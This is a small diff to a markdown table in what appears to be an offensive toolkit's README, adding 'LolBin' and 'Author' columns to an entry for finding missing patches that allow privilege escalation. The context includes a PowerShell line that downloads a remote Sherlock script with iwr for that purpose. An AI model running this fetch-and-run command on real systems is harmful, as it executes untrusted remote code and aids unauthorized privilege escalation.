@@ -541,9 +541,9 @@
 
 <br /><br />
 
-|Description|Privileges|Interpreter|
-|---|---|---|
-|Find missing software patchs for EOP|🚶 UserLand|powershell|
+|Description|Privileges|Interpreter|LolBin|Author|
+|---|---|---|---|---|
+|Find missing software patchs for EOP|🚶 UserLand|powershell|IWR|@rasta-mouse|
 
     (Find-AllVulns(iwr https://raw.githubusercontent.com/r00t-3xp10it/venom/master/aux/sherlock.ps1))
 
